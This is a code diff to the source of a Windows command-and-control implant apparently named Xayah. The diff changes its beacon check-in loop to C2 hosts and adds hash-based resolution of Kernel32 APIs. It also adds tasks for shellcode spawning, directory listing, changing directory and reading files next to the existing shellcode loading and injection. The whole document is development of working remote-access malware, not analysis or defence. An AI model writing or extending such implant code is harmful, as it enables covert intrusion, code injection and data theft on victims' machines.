@@ -45,42 +45,43 @@ XAYAH VOID XayahRoutine( VOID )
 
     for ( ;; ) {
 
-    XDBG( "XayahRoutine: attempting HttpSend check-in" );
+        /* Full metadata check-in only until the session is established. */
+        if ( !Instance->Session.Connected ) {
+            XDBG( "XayahRoutine: HttpSend check-in" );
 
-    /* ---- Initial check-in / re-registration ---- */
-    if ( !HttpSend( Instance->Config.Hosts,
-                    (PXBUFFER)Instance->Session.MetaData,
-                    &Response ) ) {
-        XDBG( "HttpSend check-in FAILED -> SLEEP_RETRY" );
-        HostFailed( &Instance->Config.Hosts );
-        goto SLEEP_RETRY;
-    }
-    XDBG( "HttpSend check-in OK" );
+            if ( !HttpSend( Instance->Config.Hosts,
+                            (PXBUFFER)Instance->Session.MetaData,
+                            &Response ) ) {
+                XDBG( "HttpSend check-in FAILED -> SLEEP_RETRY" );
+                HostFailed( &Instance->Config.Hosts );
+                goto SLEEP_RETRY;
+            }
+            XDBG( "HttpSend check-in OK" );
 
-        /* Response = AgentID (4 bytes LE) */
-        if ( Response.Buffer && Response.Length >= 4 ) {
-            UINT32 AssignedID = 0;
-            MemCopy( &AssignedID, Response.Buffer, 4 );
+            /* Response = AgentID (4 bytes LE) */
+            if ( Response.Buffer && Response.Length >= 4 ) {
+                UINT32 AssignedID = 0;
+                MemCopy( &AssignedID, Response.Buffer, 4 );
 
-            if ( AssignedID != 0 ) {
-                Instance->Session.AgentID  = AssignedID;
-                Instance->Session.Connected = TRUE;
+                if ( AssignedID != 0 ) {
+                    Instance->Session.AgentID   = AssignedID;
+                    Instance->Session.Connected = TRUE;
 
-                /* Update AgentID in both buffers */
-                UINT32 BeID = BITSWAP32( AssignedID );
-                MemCopy( C_PTR( U_PTR(((PXBUFFER)Instance->Session.MetaData)->Buffer) + 8 ),
-                         &BeID, 4 );
-                MemCopy( C_PTR( U_PTR(((PXBUFFER)Instance->Session.TaskGet)->Buffer) + 8 ),
-                         &BeID, 4 );
+                    UINT32 BeID = BITSWAP32( AssignedID );
+                    MemCopy( C_PTR( U_PTR(((PXBUFFER)Instance->Session.MetaData)->Buffer) + 8 ),
+                             &BeID, 4 );
+                    MemCopy( C_PTR( U_PTR(((PXBUFFER)Instance->Session.TaskGet)->Buffer) + 8 ),
+                             &BeID, 4 );
+                }
+
+                Instance->Win32.RtlFreeHeap( Instance->ProcessHeap, 0, Response.Buffer );
+                Response.Buffer = NULL;
+                Response.Length = 0;
             }
 
-            Instance->Win32.RtlFreeHeap( Instance->ProcessHeap, 0, Response.Buffer );
-            Response.Buffer = NULL;
-            Response.Length = 0;
+            if ( !Instance->Session.Connected )
+                goto SLEEP_RETRY;
         }
-
-        if ( !Instance->Session.Connected )
-            goto SLEEP_RETRY;
 
         /* ---- Polling loop ---- */
         do {
@@ -194,6 +195,13 @@ XAYAH BOOL XayahInit( VOID )
     /* Resolve process / pipe / I-O helpers from Kernel32 */
     Instance->Win32.CreatePipe       = (FN_CreatePipe)      LdrFunction( Instance->Modules.Kernel32, HASH_CREATEPIPE );
     Instance->Win32.CreateProcessA   = (FN_CreateProcessA)  LdrFunction( Instance->Modules.Kernel32, HASH_CREATEPROCESSA );
+    Instance->Win32.ResumeThread     = (FN_ResumeThread)    LdrFunction( Instance->Modules.Kernel32, HASH_RESUMETHREAD );
+    Instance->Win32.GetCurrentDirectoryA = (FN_GetCurrentDirectoryA)LdrFunction( Instance->Modules.Kernel32, HASH_GETCURRENTDIRECTORYA );
+    Instance->Win32.SetCurrentDirectoryA = (FN_SetCurrentDirectoryA)LdrFunction( Instance->Modules.Kernel32, HASH_SETCURRENTDIRECTORYA );
+    Instance->Win32.FindFirstFileA   = (FN_FindFirstFileA)  LdrFunction( Instance->Modules.Kernel32, HASH_FINDFIRSTFILEA );
+    Instance->Win32.FindNextFileA    = (FN_FindNextFileA)   LdrFunction( Instance->Modules.Kernel32, HASH_FINDNEXTFILEA );
+    Instance->Win32.FindClose        = (FN_FindClose)       LdrFunction( Instance->Modules.Kernel32, HASH_FINDCLOSE );
+    Instance->Win32.CreateFileA      = (FN_CreateFileA)      LdrFunction( Instance->Modules.Kernel32, HASH_CREATEFILEA );
     Instance->Win32.ReadFile         = (FN_ReadFile)         LdrFunction( Instance->Modules.Kernel32, HASH_READFILE );
     Instance->Win32.CloseHandle      = (FN_CloseHandle)      LdrFunction( Instance->Modules.Kernel32, HASH_CLOSEHANDLE );
     Instance->Win32.PeekNamedPipe    = (FN_PeekNamedPipe)    LdrFunction( Instance->Modules.Kernel32, HASH_PEEKNAMEDPIPE );
@@ -278,6 +286,11 @@ XAYAH BOOL XayahInit( VOID )
     TASK_ADD( XAYAH_CMD_INLINE_EXECUTE,    SYMBOL( TaskInlineExecute ) )
     TASK_ADD( XAYAH_CMD_SHELLCODE_LOAD,    SYMBOL( TaskShellcodeLoad ) )
     TASK_ADD( XAYAH_CMD_SHELLCODE_INJECT,  SYMBOL( TaskShellcodeInject ) )
+    TASK_ADD( XAYAH_CMD_SHELLCODE_SPAWN,   SYMBOL( TaskShellcodeSpawn  ) )
+    TASK_ADD( XAYAH_CMD_PWD,               SYMBOL( TaskPwd ) )
+    TASK_ADD( XAYAH_CMD_CD,                SYMBOL( TaskCd ) )
+    TASK_ADD( XAYAH_CMD_LS,                SYMBOL( TaskLs ) )
+    TASK_ADD( XAYAH_CMD_CAT,               SYMBOL( TaskCat ) )
     TASK_ADD( XAYAH_CMD_EXIT,              SYMBOL( TaskExit    ) )
     TASK_ADD( 0, NULL )
 
